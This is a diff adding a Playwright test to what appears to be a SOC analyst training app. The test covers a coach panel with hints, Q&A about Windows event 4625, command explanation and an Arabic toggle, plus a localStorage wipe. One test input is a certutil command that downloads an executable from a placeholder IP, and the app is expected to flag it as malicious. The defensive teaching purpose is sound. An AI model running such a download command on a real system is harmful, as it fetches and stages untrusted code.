@@ -722,3 +722,25 @@ test("training labs (Query Lab, hunts, DFIR, flashcards, KB, study plan), case t
   await expect(page).toHaveURL(/#hunt$/);
   expect(errs).toEqual([]);
 });
+
+test("offline coach: staged case hints, Ask, Explain, Arabic; and 'delete all my data' wipes this browser (Dec 15)", async ({ page }) => {
+  const errs: string[] = []; page.on("pageerror", e => errs.push(e.message));
+  await page.goto(FILE + "practice.html#monitoring");
+  await page.locator("button[aria-label^='Take ownership']").first().click();
+  await page.goto(FILE + "practice.html#monitoring/investigation"); await page.locator("a[aria-label^='Open case']").first().click();
+  await page.locator(".coach-toggle").click();
+  await page.locator("[data-next]").click(); await page.locator("[data-next]").click();
+  await expect(page.locator(".coach-body a.lk", { hasText: "Log Search for this alert" })).toBeVisible();
+  await page.locator("[data-tab=ask]").click(); await page.locator("#coach-q").fill("what is event 4625?"); await page.locator("#coach-q").press("Enter");
+  await expect(page.locator(".coach-body .coach-card b").first()).toContainText("4625");
+  await page.locator("[data-tab=explain]").click(); await page.locator("#coach-x").fill("certutil -urlcache -split -f http://198.51.100.9/a.exe C:\\Users\\Public\\a.exe");
+  await page.locator("[data-explain]").click(); await expect(page.locator(".coach-body .coach-card.bad").first()).toContainText("certutil");
+  await page.locator("[data-lang]").click(); await expect(page.locator(".coach-tabs")).toContainText("تلميحات");
+  await page.keyboard.press("Escape"); await expect(page.locator(".coach-panel")).toBeHidden();
+  await page.goto(FILE + "practice.html#data");
+  const del = page.getByRole("button", { name: "Delete all my data" }); await expect(del).toBeDisabled();
+  await page.getByLabel(/Type DELETE/).fill("delete"); await del.click();
+  await page.waitForURL(/practice\.html$/); await expect(page.locator("h1", { hasText: "Start here" })).toBeVisible();
+  expect(await page.evaluate(() => Object.keys(localStorage).filter(k => /^soc-(practice|learn|coach)$/.test(k) && localStorage.getItem(k) !== null && localStorage.getItem(k) !== "{}").length)).toBeLessThanOrEqual(1);
+  expect(errs).toEqual([]);
+});
